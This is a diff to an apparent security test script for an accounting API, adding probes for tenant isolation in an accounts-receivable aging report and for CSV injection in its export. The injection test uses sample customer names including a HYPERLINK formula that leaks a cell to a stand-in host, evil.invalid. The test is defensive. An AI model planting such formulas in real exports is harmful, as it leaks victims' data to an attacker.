@@ -471,4 +471,42 @@ rec("52 a credited return is reversed, a sales user reverses one, or stock is so
     "id" not in ret2 or any(x < 300 for x in codes) or "reversed" in statuses or sellable.get("QUAR") is not False,
     f"reverse the credited return, a sales user reverses, an order at quarantine, confirm at a warehouse made not for "
     f"sale, a sales user makes quarantine sellable -> {codes}; returns {statuses}; quarantine sellable {sellable.get('QUAR')}")
+# 53-54 AR aging (roadmap 1.8): a company sees only its own customers' debts, equal to its own 1100; another company's
+# customer is not found; a sales user reads none; in the CSV a customer named like a formula is text, never a formula
+ratelimit.current().reset()
+h_aging, b_aging = c.get("/reports/ar-aging", headers=hH).json(), c.get("/reports/ar-aging", headers=hB).json()
+h_customers = {p["id"] for p in c.get("/partners", headers=hH).json() if p["kind"] == "customer"}
+b_ids = {x["customer_id"] for x in b_aging.get("customers", [])}
+b_1100 = next(D(a["balance"]) for a in c.get("/reports/trial-balance", headers=hB).json()["accounts"] if a["code"] == "1100")
+codes = [c.get("/reports/ar-aging", headers=hB, params={"customer_id": H["cust"]}).status_code,
+         c.get("/reports/ar-aging", headers=hB, params={"customer_id": H["cust"], "format": "csv"}).status_code,
+         c.get("/reports/ar-aging", headers=h_sales).status_code,
+         c.get("/reports/ar-aging", headers=h_sales, params={"format": "csv"}).status_code]
+rec("53 another company's customers' debts are read in the AR aging, or a sales user reads it",
+    any(x < 300 for x in codes) or bool(b_ids & h_customers) or b_aging.get("matches") is not True
+    or D(b_aging["totals"]["total"]) != b_1100 or h_aging.get("matches") is not True,
+    f"B filters by H's customer (JSON, CSV), H's sales user (JSON, CSV) -> {codes}; B sees H's customers "
+    f"{sorted(b_ids & h_customers)}; B's total {b_aging.get('totals', {}).get('total')} against its 1100 {b_1100}, "
+    f"matches {b_aging.get('matches')}; H matches {h_aging.get('matches')}")
+import csv as _csv, io as _io
+buy(H, H["steel"], "4")
+names = ['=HYPERLINK("http://evil.invalid/?leak="&A1,"Open")', "+1-2", "-2+3", "@SUM(1)", "\tTAB", "\rCR"]
+for i, name in enumerate(names):
+    cid = mk(hH, "/partners", {"kind": "customer", "name": name, "state_code": "27"})
+    o = c.post("/sales-orders", headers=hH, json={"customer_id": cid, "warehouse_id": H["wh"], "lines": [
+        {"item_id": H["steel"], "qty": "0.5", "unit_price": "10"}]}).json()
+    c.post(f"/sales-orders/{o['id']}/confirm", headers=hH)
+    sh = c.post(f"/sales-orders/{o['id']}/shipments", headers=hH, json={"lines": [{"line_id": o["lines"][0]["id"], "qty": "0.5"}]}).json()
+    c.post(f"/sales-orders/{o['id']}/shipments/{sh['id']}/invoice", headers=hH)
+got = c.get("/reports/ar-aging", headers=hH, params={"format": "csv"})
+cells = list(_csv.reader(_io.StringIO(got.content.decode("utf-8").lstrip("\ufeff"))))
+text = [x for row in cells[1:] for x in row[1:4]]
+raw = [x for x in text if x[:1] in ("=", "+", "-", "@", "\t", "\r")]
+money = [x for row in cells[1:] for x in row[8:] if x]
+unsafe_money = [x for x in money if not all(ch.isdigit() or ch == "." for ch in x)]
+shown = sum(any(x == "'" + n for x in text) for n in names)
+rec("54 a customer named like a formula reaches the AR aging CSV as a formula (CSV injection)",
+    got.status_code != 200 or bool(raw) or bool(unsafe_money) or shown != len(names),
+    f"CSV {got.status_code}, {len(cells) - 1} rows; text cells starting with = + - @ tab CR: {raw!r}; "
+    f"money cells not plain decimals: {unsafe_money!r}; {shown} of {len(names)} names written with an apostrophe")
 print("\nSUMMARY:", sum(h for _, h, _ in res), "of", len(res), "probes succeeded as attacks")
